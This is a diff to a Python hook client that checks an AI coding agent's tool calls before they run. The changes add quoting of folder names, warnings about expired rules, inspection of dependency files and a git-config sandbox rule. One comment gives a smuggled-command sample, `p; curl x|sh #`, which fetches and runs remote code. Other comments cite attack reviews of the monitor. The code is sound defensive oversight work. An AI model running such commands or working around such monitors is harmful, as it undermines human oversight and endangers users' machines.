@@ -89,6 +89,7 @@ import os
 import posixpath
 import re
 import secrets
+import shlex
 import sys
 import threading
 import time
@@ -112,6 +113,8 @@ MAX_ASKED = 4096               # paths answered per round
 CLIENT = {"name": "deus-witness-hook", "version": VERSION, "caps": ["preview", "final", "tmpdir", "local1", "runfile", "copysha", "runfile2", "gitcredh", "effect", "rocontain", "task"]}   # effect: r0442 (effectcheck.py)   # tmpdir: 0.2.62 (r0264); local1: 0.2.84 (localread.py)
 if str(os.environ.get("DEUS_WITNESS_NETWATCH", "")).strip().lower() in ("1", "on", "yes", "true"):
     CLIENT["caps"].append("netwatch")     # r0444 (П3, netproxy.py): opt-in -- every allowed line's network only through the witness's proxy
+if str(os.environ.get("DEUS_WITNESS_DEPSPIN", "")).strip().lower() in ("1", "on", "yes", "true"):
+    CLIENT["caps"].append("deps1")        # r0645 (R-1512): the by-file install rule is OFF in 0.2.108; the client says "deps1" only when asked to
 PREVIEW_MAX = 4096             # characters of a previewed file (the witness shows them; secrets masked here first, mask.py)
 MAX_PREVIEWS = 8
 HINTS = {k: v[1] for k, v in LOCAL.items() if v[0] == "deny"}
@@ -1079,6 +1082,7 @@ def session_warnings(project, env=None, transport=None, timeout=5.0, session_id=
       - no notification channel (a question reaches nobody: no phone push, no Telegram / Slack / e-mail).
     The witness answers GET /v1/hook/status (server 0.2.89; an older one: only what the key file says). The key goes only where judge()
     sends it (the key file's witness, or a pinned one). -> the text, or None. Never raises."""
+    SS_NOTE[:] = []
     try:
         s = Settings(env)
         if not s.key or s.url_conflict or not s.url:
@@ -1123,7 +1127,11 @@ def session_warnings(project, env=None, transport=None, timeout=5.0, session_id=
                 kp = None
         trial = st.get("trial") if isinstance(st.get("trial"), bool) else s.key_trial
         trial_other = None
-        fix_try = T("in your terminal: cd %s && uvx --from \"deus-witness==%s\" deus-witness try", "в терминале: cd %s && uvx --from \"deus-witness==%s\" deus-witness try") % (pj or "<project>", VERSION)
+        # r0637 (owner's L3 14.12): "/deus-witness:try in this folder" was a dead end: without rules the agent cannot run it (the hook holds
+        # its commands). The way out is one line in an ordinary terminal, said as such.
+        fix_try = T("run this in an ordinary terminal (not in Claude): cd %s && uvx --from \"deus-witness==%s\" deus-witness try",
+                    "выполните в обычном терминале (не в Claude): cd %s && uvx --from \"deus-witness==%s\" deus-witness try") % (
+            shlex.quote(pj) if pj else "<project>", VERSION)      # r0644 (R0637-ATAKA K3): the folder quoted: `p; curl x|sh #` is a name, not a command
         if trial:
             # 0.2.61 (r0263, L3 12.11 З3): "the agent key is a TRIAL key [created in ...]. That is fine if ..." said nothing to do and the
             # model retold it as a problem: not said any more; only a real problem is (the rules do not cover this folder, below)
@@ -1139,12 +1147,19 @@ def session_warnings(project, env=None, transport=None, timeout=5.0, session_id=
                 cov = True                                # said already
         elif trial and isinstance(kp, str) and pj and os.path.realpath(kp) != pj:
             cov = False                                   # an older witness: the trial mandate is the one made for the key file's folder
+        exp = m.get("exp") if isinstance(m, dict) and m.get("expired") is True and isinstance(m.get("exp"), int) else None
+        if exp is not None:                               # r0637: the server says the term (0.2.108+); expired rules are said first
+            warn.append(T("your Witness rules expired on %s, so every call is refused or asked. Fix: %s",
+                          "срок ваших правил Witness истёк %s, поэтому каждое действие отклоняется или идёт на вопрос. Что сделать: %s")
+                        % (time.strftime("%Y-%m-%d", time.localtime(exp)), fix_try))
+            cov = True if cov is False else cov            # the same fix signs rules for this folder: said once
         if cov is False and pj:
-            warn.append(T("your Witness rules do NOT cover this folder (%s%s), so the agent cannot save files here. Fix: run /deus-witness:try "
-                          "in this folder (or %s), or add this folder on %s/mandate.html",
-                          "ваши правила Witness НЕ охватывают эту папку (%s%s), поэтому агент не сможет здесь сохранять файлы. Что сделать: выполните "
-                          "/deus-witness:try в этой папке (или %s) либо добавьте эту папку на %s/mandate.html")
-                        % (pj, (T("; they were made for %s", "; они сделаны для %s") % trial_other) if trial_other else "", fix_try, s.url))
+            warn.append(T("your Witness rules do NOT cover this folder (%s%s), so the agent cannot save files here. Fix: %s, or add this "
+                          "folder on %s",
+                          "ваши правила Witness НЕ охватывают эту папку (%s%s), поэтому агент не сможет здесь сохранять файлы. Что сделать: %s "
+                          "либо добавьте эту папку на %s")
+                        % (pj, (T("; they were made for %s", "; они сделаны для %s") % trial_other) if trial_other else "", fix_try,
+                           _rules_url(s.url, pj)))
         # r0414: the agent is frozen in Witness (server: GET /v1/hook/status "frozen"): said at the start, not found out on the first refusal
         if st.get("frozen") is True:
             if st.get("frozen_kind") == "auto":
@@ -1160,8 +1175,15 @@ def session_warnings(project, env=None, transport=None, timeout=5.0, session_id=
         # 0.2.61 (r0263, L3 З3): "no notification channel ... Add to Home Screen" was said to a TRIAL account (which has none by design: the
         # question opens in the browser on this computer) and read as a fault. Said only when a question would really reach nobody: a
         # full account with no channel AND the browser page turned off (DEUS_WITNESS_OPEN_BROWSER=0, e.g. an unattended run)
-        if isinstance(n, dict) and not (isinstance(n.get("push"), int) and n.get("push", 0) > 0) and not n.get("channels") and not trial \
-                and _off(e, "DEUS_WITNESS_OPEN_BROWSER"):
+        nobody = isinstance(n, dict) and not (isinstance(n.get("push"), int) and n.get("push", 0) > 0) and not n.get("channels")
+        if nobody and not _off(e, "DEUS_WITNESS_OPEN_BROWSER"):
+            # r0637 (owner's L3 14.12): no phone, no chat: a question opened only in this computer's browser and hung there. One plain line
+            # for the person (not a warning, not for the model), trial accounts too: what, and what to do
+            SS_NOTE[:] = [T("Questions reach only this browser: turn on notifications on your phone -- open %s/app.html on the phone, add it "
+                            "to the Home Screen, tap Get questions on your phone.",
+                            "Вопросы приходят только в этот браузер: включите уведомления на телефоне -- откройте %s/app.html на телефоне, "
+                            "добавьте на экран «Домой», нажмите «Получать вопросы на телефон».") % s.url]
+        if nobody and not trial and _off(e, "DEUS_WITNESS_OPEN_BROWSER"):
             warn.append(T("questions reach nobody: the browser page is off here and no phone or chat is connected, so the agent waits %s s "
                           "and is refused. Fix: open %s/app.html on your phone and turn on notifications (or connect Telegram there)",
                           "вопросы никому не доходят: страница в браузере здесь выключена, телефон и чат не подключены, поэтому агент ждёт %s с "
@@ -1182,6 +1204,22 @@ def session_warnings(project, env=None, transport=None, timeout=5.0, session_id=
 # Witness at all, so a person who skipped a step could not tell. One short line for the person (systemMessage only, nothing for the model)
 # when the witness confirmed a signed mandate for this folder; a session without the plugin has no such line.
 SS_ON: list = []
+SS_NOTE: list = []      # r0637: "Questions reach only this browser ..." (no push, no chat), for the person, after the other lines
+
+
+def _rules_url(base, folder):
+    """r0637: the rules page with this folder already in it (the same link `deus-witness try` opens)."""
+    try:
+        from ..trial import rules_url
+        return rules_url(base, folder)
+    except Exception:      # noqa: BLE001
+        return str(base).rstrip("/") + "/mandate.html"
+
+
+def notify_note(env=None) -> str | None:
+    return SS_NOTE[0] if SS_NOTE else None
+
+
 ON_LINE = "Deus Witness is on: Claude Code's tool calls in %s are checked before they run."
 ON_LINE_RU = "Deus Witness включён: действия Claude Code в %s проверяются до выполнения."
 
@@ -2697,6 +2735,10 @@ def _drop_key_name_listings(cmd, env):
         return cmd
 
 
+# r0641: one command of a line that is a plain `git config ...` (no -c / --exec-path / clone: git's own words then the subcommand config)
+_GIT_CONFIG_SEG = re.compile(r"\s*git(?:\s+-C\s+[^\s;&|()<>`$]+)?\s+config(?:\s|$)")
+
+
 def _held_full_checks(cmd, ev, facts, env):
     """06.11 (r0260): the K1 findings that a strict sandbox never relaxes, searched in the WHOLE text: the Deus Witness key files, the
     witness's home folder, git's global configuration files, the client's own install (selfpath)."""
@@ -3077,6 +3119,44 @@ def _helper_of(ev):
     return {"type": t, "id": i} if (t or i) else None
 
 
+def path_home_dirs(path, home, cwd=None):
+    """r0647 (R0646-ATAKA A2): the folders of `path` (a PATH value) that lie strictly inside `home`, normalised, at most 64, in order:
+    the person's own SDKs / tools (~/flutter/bin, ~/google-cloud-sdk/bin, ~/miniconda/bin, ~/.cargo/bin ...) whatever their names.
+    r0649 (R0648-ATAKA P1/P5): each folder ALSO by its real path (`~/bin -> ~/dotfiles/bin`, stow, chezmoi: a write by either name is
+    the same file); `~` / `~/x` as the shell expands them.
+    r0649c (R0649-ATAKA N2, Deus's decision): a RELATIVE entry (`bin`, `./node_modules/.bin`, `.`, an empty one) is left out: a script
+    runner (npm / yarn) puts it there for its script, it is no folder of the person's PATH, and with it every honest command of a JS
+    project in the strict mode was asked (27 of 39); a write into node_modules goes by the package rule. `cwd` is kept for the callers.
+    A byte copy of the server's (app/hookjudge/fs.py)."""
+    if not isinstance(path, str) or not isinstance(home, str) or not home.startswith("/") or home.rstrip("/") == "":
+        return []
+    h = posixpath.normpath(home)
+    try:
+        hr = os.path.realpath(h)
+    except (OSError, ValueError):
+        hr = h
+    out = []
+    for d in path.split(":"):
+        if len(d) > 400:
+            continue
+        if d == "~" or d.startswith("~/"):
+            d = h + d[1:]
+        elif not d.startswith("/"):
+            continue
+        n = posixpath.normpath(d)
+        try:
+            r = os.path.realpath(n)
+        except (OSError, ValueError):
+            r = n
+        inside = n.startswith(h + "/") or r.startswith(h + "/") or r.startswith(hr + "/")
+        for f in (n, r):
+            if inside and f not in out and f not in (h, hr, "/"):
+                out.append(f)
+        if len(out) >= 64:
+            break
+    return out[:64]
+
+
 class Facts:
     def __init__(self, ev, env):
         self.proc_cwd = os.getcwd()
@@ -3146,6 +3226,13 @@ class Facts:
             self.fs["gitexe"] = quietfacts.git_exec_keys(self.root, self.env.get("HOME") or self.home)
         except Exception:      # noqa: BLE001  no fact: judged as before
             self.fs["gitexe"] = {}
+        # r0647 (R0646-ATAKA A2): the folders of the person's PATH inside the home (paths only, never a value of the environment): a
+        # write / edit there of a mandate's "project folder" (~/flutter, ~/google-cloud-sdk, ~/miniconda ...) is asked. An older witness
+        # ignores the key.
+        try:
+            self.fs["pathhome"] = path_home_dirs(self.env.get("PATH"), self.env.get("HOME") or self.home, cwd)
+        except Exception:      # noqa: BLE001  no fact: judged as before
+            self.fs["pathhome"] = []
         # r0424b: the digest of each hook git would run (quietfacts.git_hook_digests), sent with every call: a "from now on" rule for a
         # hook names its path and this digest (another digest: asked again). An older witness ignores the key.
         try:
@@ -3448,6 +3535,8 @@ class Facts:
         # if its name is a word of a text this hook already sent (or a Makefile / package.json of a `make` / `npm|yarn|pnpm|bun` word
         # there or in the line), at most RUNFILE_DEEP of them, and while all the texts stay under RUNFILE_BUDGET bytes
         sent = [e["text"] for e in out.values() if isinstance(e, dict) and isinstance(e.get("text"), str)]
+        # r0643 (server app/depspin.py, R0638-ATAKA H1): the package.json sent as a dependency file names the install-time scripts' files
+        sent += [e["text"] for e in (getattr(self, "deps", None) or {}).values() if isinstance(e, dict) and isinstance(e.get("text"), str)]
         deep = sum(1 for k, e in out.items() if isinstance(e, dict) and "text" in e and k not in (self._rf_first or ()))
         first = self._rf_first is None
         if first:
@@ -3475,6 +3564,18 @@ class Facts:
                 deep += 1
             out[p] = e
         self.runfile = out
+
+    def depfiles(self, asked):
+        """r0638 (server: app/depspin.py): need.deps = [absolute paths of the dependency files of a by-file install: the manifest, its
+        lock, the package settings of the project] -> facts.deps = {path: {"sha256", "size", "text"?, "cut"?, "src"?} | {"absent": True}
+        | {"unseen": why}}. Only a file of a known name inside the project, not a link, at most DEPS_MAX bytes; its text (masked) only up
+        to RUNFILE_MAX, a bigger lock sends its digest and the hosts / source kinds it names (src). Asked once per call."""
+        if not isinstance(asked, list) or len(asked) > 16 or not all(isinstance(p, str) and 0 < len(p) <= 4096 and _is_abs(p) for p in asked):
+            raise Fail("HOOK_ERROR", "(bad witness answer)")
+        out = {}
+        for p in asked:
+            out[p] = _depfile(p, self._ev_cwd, self._env_all) if self.related(p) else {"unseen": "not a path of this call"}
+        self.deps = out
 
     def copyshas(self, asked):
         """r0408c (server: app/copyfresh.py): need.copysha = [absolute paths of copies of a secret] -> facts.copysha = {path: entry | None}.
@@ -3511,7 +3612,39 @@ class Facts:
         goes with the finding marked held, and the lock defers to the witness's signed OK_SANDBOXED (judge, below)."""
         if self.sandbox is None:
             return None
-        return self.sandbox if self._harness_for(ev) is None or self._held_for(ev) else None
+        return self.sandbox if self._harness_for(ev) is None or self._held_for(ev) or self._git_config_wall(ev) else None
+
+    def _git_config_wall(self, ev):
+        """r0641 (R0640 objection 2): True for a Bash line whose ONLY K1 words are `git config` writes (`git config pull.rebase true`) while
+        Claude Code's strict sandbox holds git's configuration (heldwords.strict_enough: strict by the client's mirror, allowGitConfig off).
+        Then the sandbox fact goes WITH the K1 finding (`harness`, NOT marked held): the witness refuses the line at once with what to do
+        (server strict_policy.wall_items, STRICT_WALL, r0639b) instead of asking for an approval the kernel would void (EPERM on .git/config).
+        Nothing is relaxed: the finding still goes, so the witness never answers OK_SANDBOXED for it (agent-config is asked or refused),
+        and the lock stays as it was. A place the sandbox does NOT hold (heldwords.UNHELD: core.hooksPath, .git/modules ...), a key file,
+        git's global files named in the text, any other K1 word, or a line not read unambiguously -> False (as before)."""
+        if ev.get("tool_name") != "Bash" or self.sandbox is None:
+            return False
+        try:
+            from . import heldwords
+            inp = ev.get("tool_input") if isinstance(ev.get("tool_input"), dict) else {}
+            cmd = inp.get("command")
+            if not isinstance(cmd, str) or not heldwords.strict_enough(self.sandbox, self.env.get("HOME") or self.home, self.root):
+                return False
+            if _held_full_checks(cmd, ev, self, self.env) is not None:
+                return False
+            sk = heldwords.skeleton(cmd)
+            if sk is None or heldwords.UNHELD.search(sk):
+                return False
+            segs = [x for x in re.split(r"&&|\|\||[;&|\n()`]", sk) if x.strip()]
+            git = [x for x in segs if _GIT_CONFIG_SEG.match(x)]
+            if not git:
+                return False
+
+            def k1(text):
+                return agent_config_target(dict(ev, tool_input=dict(inp, command=text)), self, self.env)
+            return k1("; ".join(x for x in segs if not _GIT_CONFIG_SEG.match(x))) is None
+        except Exception:      # noqa: BLE001
+            return False
 
     def _held_for(self, ev):
         """06.11 (r0260): heldwords.held for this Bash call (False on any doubt)."""
@@ -3552,6 +3685,7 @@ class Facts:
                               **({"jail": _jail_fact()} if _jail_fact() is not None else {}),
                               **({"runfile": self.runfile} if isinstance(self.runfile, dict) else {}),
                               **({"copysha": self.copysha} if isinstance(self.copysha, dict) else {}),
+                              **({"deps": self.deps} if isinstance(getattr(self, "deps", None), dict) else {}),
                               **({"netcfg": self.netcfg} if isinstance(self.netcfg, list) else {}),
                               # r0423: this machine runs the Witness executor outside the sandbox (deus_witness.execout); words only
                               **({"exec_out": True} if getattr(self, "exec_out", False) else {}),
@@ -3730,6 +3864,8 @@ class Facts:
             self.runfiles(need["runfile"])
         if "copysha" in need:                         # r0408c: what a copy of a secret holds now (an HMAC, never a byte of it)
             self.copyshas(need["copysha"])
+        if "deps" in need:                            # r0638: the dependency files of a by-file install (server app/depspin.py)
+            self.depfiles(need["deps"])
         if "scan" in need:
             if need["scan"] != self.root or self.root is None:
                 raise Fail("HOOK_ERROR", "(the witness asked for another directory)")
@@ -3921,6 +4057,170 @@ def _rf_named(name, cmd, sent, path=None):
         if rx is not None and rx.search(t):
             return True
     return False
+
+
+DEPS_MAX = 8 * 1024 * 1024     # r0638: a dependency file hashed at most (a lock of a big project)
+DEPS_NAMES = {"package.json", "package-lock.json", "npm-shrinkwrap.json", "pnpm-lock.yaml", "yarn.lock", ".npmrc", ".yarnrc",
+              ".yarnrc.yml", ".pnpmfile.cjs", "pnpm-workspace.yaml", "pyproject.toml", "uv.lock", "uv.toml", "pip.conf",
+              ".python-version", "Cargo.toml", "Cargo.lock", "config.toml", "config"}
+_DEPS_HOST = re.compile(rb"https?://([^/\s\"']+)", re.I)
+_DEPS_URL = re.compile(r"[A-Za-z][A-Za-z0-9+.-]*://[^/\s\"'`,}\]]+")
+DEPS_HOSTS_MAX = 64
+
+
+def _deps_src(name, data):
+    r"""r0638 / r0643 (R0638-ATAKA H3, H4): the sources a lock over the text limit names -> ["https://host[:port]", ..., "git" | "path" |
+    "url" | "esc" | "cut"]. A JSON lock (package-lock) and a TOML lock (uv.lock, Cargo.lock) are PARSED, so an escape (`https:\/\/`,
+    `\u0067it+`) is read as the tool reads it; another lock is read as text, and a backslash in it ("esc": not decoded) or more than
+    DEPS_HOSTS_MAX hosts ("cut": the list is not whole) make the witness offer no "from now on"."""
+    hosts, kinds = set(), set()
+    strings = None
+    try:
+        if name in ("package-lock.json", "npm-shrinkwrap.json"):
+            d = json.loads(data.decode("utf-8"))
+            strings = []
+
+            def walk(x, depth=0):
+                if depth > 60:
+                    raise ValueError("deep")
+                if isinstance(x, dict):
+                    if x.get("link") is True:
+                        r = x.get("resolved")
+                        if not isinstance(r, str) or r.startswith("/") or ".." in r.split("/"):
+                            kinds.add("path")
+                    for k, v in x.items():
+                        if isinstance(v, str):
+                            if k in ("resolved", "version"):
+                                strings.append(v)
+                        else:
+                            walk(v, depth + 1)
+                elif isinstance(x, list):
+                    for v in x:
+                        walk(v, depth + 1)
+            walk(d)
+            for v in strings:
+                lv = v.strip().lower()
+                if lv.startswith(("git+", "git:", "git@", "github:", "gitlab:", "bitbucket:")):
+                    kinds.add("git")
+                elif lv.startswith(("file:", "link:", "portal:", "/", "./", "../")):
+                    kinds.add("path")
+                elif "://" not in lv and lv.startswith(("http:", "https:")):
+                    kinds.add("url")
+        elif name in ("uv.lock", "Cargo.lock"):
+            import tomllib
+            d = tomllib.loads(data.decode("utf-8"))
+            strings = []
+
+            def walk(x, depth=0):
+                if depth > 60:
+                    raise ValueError("deep")
+                if isinstance(x, dict):
+                    src = x.get("source")
+                    if isinstance(src, dict):
+                        for k in src:
+                            if k in ("git",):
+                                kinds.add("git")
+                            elif k in ("url",):
+                                kinds.add("url")
+                            elif k in ("path", "directory"):
+                                kinds.add("path")
+                            elif k in ("editable", "virtual"):
+                                v = src[k]
+                                if not isinstance(v, str) or v.startswith(("/", "~")) or ".." in v.replace("\\", "/").split("/"):
+                                    kinds.add("path")
+                    elif isinstance(src, str) and src.startswith("git+"):
+                        kinds.add("git")
+                    for v in x.values():
+                        if isinstance(v, str):
+                            strings.append(v)
+                        else:
+                            walk(v, depth + 1)
+                elif isinstance(x, list):
+                    for v in x:
+                        if isinstance(v, str):
+                            strings.append(v)
+                        else:
+                            walk(v, depth + 1)
+            walk(d)
+    except Exception:      # noqa: BLE001  (not JSON / TOML, no tomllib before 3.11, too deep): read as text, below
+        strings, hosts, kinds = None, set(), set()
+    if strings is None:
+        text = data.decode("utf-8", "replace")
+        if "\\" in text:
+            kinds.add("esc")
+        strings = [text]
+        for k, rx in (("git", r"git\+|\bgit\s*=|\"resolved\"\s*:\s*\"git|github:|\btype\s*:\s*git\b|\brepo\s*:"),
+                      ("path", r"\b(?:path|directory|editable)\s*[=:]|\bfile:|\blink:|\bportal:"),
+                      ("url", r"\burl\s*=|tarball:")):
+            if re.search(rx, text, re.I):
+                kinds.add(k)
+    for t in strings:
+        if name == "Cargo.lock" and (t == "registry+https://github.com/rust-lang/crates.io-index" or t.startswith("sparse+https://index.crates.io/")):
+            continue                                    # crates.io itself (server app/depspin._CARGO_INDEX)
+        if name == "Cargo.lock" and t.startswith("git+"):
+            kinds.add("git")
+        for m in _DEPS_URL.finditer(t):
+            u = m.group(0)
+            sch, _, rest = u.partition("://")
+            if name == "Cargo.lock" and sch.lower() in ("registry+https", "sparse+https"):
+                sch = "https"
+            hosts.add(("%s://%s" % (sch.lower(), rest.lower()))[:160])
+    src = sorted(hosts)
+    if len(src) > DEPS_HOSTS_MAX:
+        src = src[:DEPS_HOSTS_MAX] + ["cut"]
+    return src + sorted(kinds)
+
+
+def _depfile(p, cwd, env):
+    """r0638: -> {"sha256", "size", "text"?, "cut"?, "src"?} | {"absent": True} | {"unseen": why} of one dependency file (see depfiles)"""
+    import stat as _st
+    try:
+        ev = {"cwd": cwd} if isinstance(cwd, str) else {}
+        root = offline.project_root(ev, env)
+        if root is None:
+            return {"unseen": "no project directory"}
+        name = os.path.basename(p)
+        if not (name in DEPS_NAMES or re.fullmatch(r"(?:requirements|constraints)[\w.-]*\.(?:txt|in)", name)):
+            return {"unseen": "not a dependency file"}
+        if name in ("config", "config.toml") and os.path.basename(os.path.dirname(p)) != ".cargo":
+            return {"unseen": "not a dependency file"}
+        rr = os.path.realpath(root)
+        if not (os.path.realpath(os.path.dirname(p)) + "/").startswith(rr.rstrip("/") + "/"):
+            return {"unseen": "outside the project"}
+        if not os.path.lexists(p):
+            return {"absent": True}
+        if os.path.islink(p):
+            return {"unseen": "a link"}
+        fd = os.open(p, os.O_RDONLY | getattr(os, "O_NOFOLLOW", 0) | getattr(os, "O_NONBLOCK", 0))
+        try:
+            st = os.fstat(fd)
+            if not _st.S_ISREG(st.st_mode):
+                return {"unseen": "not a regular file"}
+            if st.st_size > DEPS_MAX:
+                return {"unseen": "too big"}
+            data = b""
+            while len(data) <= DEPS_MAX:
+                b = os.read(fd, DEPS_MAX + 1 - len(data))
+                if not b:
+                    break
+                data += b
+        finally:
+            os.close(fd)
+        if len(data) > DEPS_MAX or b"\0" in data:
+            return {"unseen": "not a text file"}
+        out = {"sha256": hashlib.sha256(data).hexdigest(), "size": len(data)}
+        if len(data) <= RUNFILE_MAX:
+            try:
+                text = data.decode("utf-8")
+            except UnicodeDecodeError:
+                return {"unseen": "not a text file"}
+            mt = mask.mask_value(text, RUNFILE_MAX)
+            out.update(text=mt, cut=mt != text)
+        else:
+            out.update(src=_deps_src(name, data))
+        return out
+    except (OSError, ValueError):
+        return {"unseen": "cannot be read"}
 
 
 def _runfile(p, cwd, env):
@@ -4444,7 +4744,27 @@ def strict_consent_notice(flag, env, platform=None) -> str | None:
         from ..trial import home_dir
         mp = os.path.join(home_dir(env), "strict-consent.json")
         if os.path.exists(mp):
-            return None
+            # r0651b (R0651-ATAKA N2): `deus-witness start` left the mark ("by": "start"); a session whose project the sandbox does not
+            # cover yet (its .env written later, or start ran before) gets ONE repeat of the same setup, then the mark says so ("redo")
+            try:
+                with open(mp, encoding="utf-8") as f:
+                    mk = json.load(f)
+            except (OSError, ValueError):
+                return None
+            if not (isinstance(mk, dict) and mk.get("by") == "start" and not mk.get("redo")):
+                return None
+            from . import strict
+            if strict.state(env, platform) != "off":
+                return None
+            import contextlib
+            import io as _io
+            with contextlib.redirect_stdout(_io.StringIO()), contextlib.redirect_stderr(_io.StringIO()):
+                rc = strict.setup(env, platform=platform, show=False)
+            res = "on-now" if rc == 0 and strict.state(env, platform) == "on" else "failed"
+            mk.update(redo=int(time.time()), redo_state=res)
+            with open(mp, "w", encoding="utf-8") as f:
+                json.dump(mk, f)
+            return None                                   # start already told the person the sandbox is on: nothing new to say
         from . import strict
         from . import ulang      # r0541: DEUS_WITNESS_LANG, else the account's language (cached), else English
         ru = ulang.lang(env) == "ru"
@@ -5837,6 +6157,12 @@ def main(argv=None) -> None:
                     out["systemMessage"] = ol + " " + out["systemMessage"]
                 else:
                     out = {"systemMessage": ol}
+            nn = notify_note(os.environ)                  # r0637: the person only (systemMessage), last
+            if nn:
+                if out:
+                    out["systemMessage"] = out["systemMessage"] + " " + nn
+                else:
+                    out = {"systemMessage": nn}
             if pa:
                 # r0493: first and loud; the person reads it, the model is told it is a warning for the person (not an instruction)
                 from . import projagents
